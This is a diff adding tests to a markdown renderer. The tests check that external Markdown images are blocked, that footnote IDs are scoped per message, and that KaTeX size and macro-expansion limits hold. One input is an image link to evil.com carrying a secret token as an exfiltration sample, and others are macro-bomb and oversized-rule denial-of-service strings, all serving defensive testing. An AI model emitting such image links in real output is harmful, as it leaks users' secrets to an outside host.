@@ -206,4 +206,43 @@ describe('markdown renderer', () => {
     expect(renderMarkdown('')).toBe('')
     expect(renderMarkdown('   \n\t  ')).toBe('')
   })
+
+  it('blocks external Markdown images to prevent data exfiltration', () => {
+    const html = renderMarkdown(
+      '正文 ![敏感图](https://evil.com/steal?token=secret) 以及 ![](https://tracker.test/p.gif)',
+    )
+    expect(html).not.toContain('<img')
+    expect(html).not.toContain('evil.com')
+    expect(html).not.toContain('tracker.test')
+    expect(html).toContain('md-img-blocked')
+    expect(html).toContain('[图片：敏感图]')
+    expect(html).toContain('[图片]')
+  })
+
+  it('scopes footnote anchor IDs per docId so multiple messages do not collide', () => {
+    const src = '说明[^1]。\n\n[^1]: 注释内容。'
+    const htmlA = renderMarkdown(src, { docId: 'msg-1' })
+    const htmlB = renderMarkdown(src, { docId: 'msg-2' })
+    expect(htmlA).toContain('href="#fn-msg-1-1"')
+    expect(htmlA).toContain('id="fnref-msg-1-1"')
+    expect(htmlA).toContain('id="fn-msg-1-1"')
+    expect(htmlB).toContain('href="#fn-msg-2-1"')
+    expect(htmlB).toContain('id="fnref-msg-2-1"')
+    expect(htmlB).toContain('id="fn-msg-2-1"')
+    expect(htmlA).not.toContain('#fn-msg-2-1')
+  })
+
+  it('enforces KaTeX maxSize and maxExpand limits against layout/macro DoS', () => {
+    // Macro expansion bomb must not hang or throw; throwOnError: false renders error span safely.
+    const macroBomb = renderMarkdown('$\\def\\a{\\a}\\a$')
+    expect(macroBomb).toContain('md-math-inline')
+    expect(macroBomb).toContain('katex-error')
+
+    // Oversized rule gets clamped by maxSize: 20 (HTML styles emit 20em, never 999em).
+    const hugeRule = renderMarkdown('$\\rule{999em}{999em}$')
+    expect(hugeRule).toContain('md-math-inline')
+    expect(hugeRule).toContain('border-right-width:20em')
+    expect(hugeRule).toContain('width="20em"')
+    expect(hugeRule).not.toContain('border-right-width:999em')
+  })
 })
